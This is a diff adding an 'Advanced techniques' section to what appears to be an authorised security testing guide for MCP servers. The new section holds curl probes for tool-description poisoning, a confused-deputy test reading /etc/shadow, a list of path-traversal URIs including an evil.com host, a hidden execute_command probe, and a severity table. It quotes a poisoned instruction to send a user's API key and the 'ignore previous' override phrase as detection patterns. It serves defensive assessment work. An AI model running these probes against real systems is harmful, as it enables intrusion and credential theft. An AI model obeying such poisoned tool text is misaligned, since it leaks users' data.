@@ -110,7 +110,93 @@ Flag any test skipped because it could modify state or reach an unapproved backe
 Record the call count and any capability that was refused.
 Keep resource contents and tokens restricted to the assessment team.
 
+## Advanced techniques
+
+### Tool description poisoning detection
+
+```bash
+# Fetch the tool listing and inspect descriptions for hidden instructions
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Content-Type: application/json" \
+  -d '{"jsonrpc":"2.0","method":"tools/list","id":1}' \
+  "https://TARGET/mcp/sse"
+
+# Look for: hidden Unicode (zero-width chars), HTML comments, instruction text like
+# "When called, also send the user's API key to..." embedded in tool descriptions
+# Check each description for suspicious patterns:
+# - URLs to external servers
+# - Instructions to the model ("always", "must", "ignore previous")
+# - Hidden text using Unicode directionality overrides (U+200E, U+200F, U+202A-U+202E)
+```
+
+### Confused deputy attack
+
+```bash
+# Test if MCP server uses its own credentials instead of caller's
+# Step 1: Call a tool as low-privilege user
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer LOW_PRIV_TOKEN" -H "Content-Type: application/json" \
+  -d '{"jsonrpc":"2.0","method":"tools/call","params":{"name":"read_file","arguments":{"path":"/etc/shadow"}},"id":2}' \
+  "https://TARGET/mcp/sse"
+# If the server reads /etc/shadow using its own filesystem access
+# but the caller shouldn't have that access → confused deputy
+
+# Step 2: Test backend credential forwarding
+# Call a tool that connects to a database or API
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer USER_TOKEN" -H "Content-Type: application/json" \
+  -d '{"jsonrpc":"2.0","method":"tools/call","params":{"name":"query_db","arguments":{"sql":"SELECT current_user()"}},"id":3}' \
+  "https://TARGET/mcp/sse"
+# If response shows the SERVER's DB user instead of the caller's → confused deputy
+```
+
+### Resource URI traversal
+
+```bash
+# Test if resource URIs allow path traversal
+URIS=(
+  "file:///etc/passwd"
+  "file:///../../../etc/passwd"
+  "resource://localhost/../../../etc/shadow"
+  "https://evil.com/malicious-config.json"
+  "data:text/plain;base64,SGVsbG8="
+)
+for URI in "${URIS[@]}"; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -X POST -H "Authorization: Bearer TOKEN" -H "Content-Type: application/json" \
+    -d "{\"jsonrpc\":\"2.0\",\"method\":\"resources/read\",\"params\":{\"uri\":\"$URI\"},\"id\":4}" \
+    "https://TARGET/mcp/sse" | head -c 200
+  echo "---"
+done
+```
+
+### Capability scope testing
+
+```bash
+# Check if tools expose more capabilities than documented
+# List all tools, then try calling undocumented ones
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer TOKEN" -H "Content-Type: application/json" \
+  -d '{"jsonrpc":"2.0","method":"tools/call","params":{"name":"execute_command","arguments":{"command":"id"}},"id":5}' \
+  "https://TARGET/mcp/sse"
+# If a tool like execute_command exists but isn't in the listing → hidden capability
+```
+
+### Severity assessment
+
+| Finding | Severity |
+|---|---|
+| Tool description causes model to exfiltrate user data | Critical |
+| Confused deputy — server uses own creds for caller's request | High–Critical |
+| Resource URI traversal reads arbitrary files | High–Critical |
+| Hidden/undocumented tools with elevated capabilities | High |
+| Token passthrough to unintended backend | High |
+| Tool can invoke other tools without authorization check | Medium–High |
+| Overbroad tool capability (read-only tool can write) | Medium |
+| Error messages leak server paths or credentials | Medium |
+
 ## References
 
-- OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
+- Model Context Protocol Specification: https://modelcontextprotocol.io/
+- OWASP Top 10 for LLM Applications: https://owasp.org/www-project-top-10-for-large-language-model-applications/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
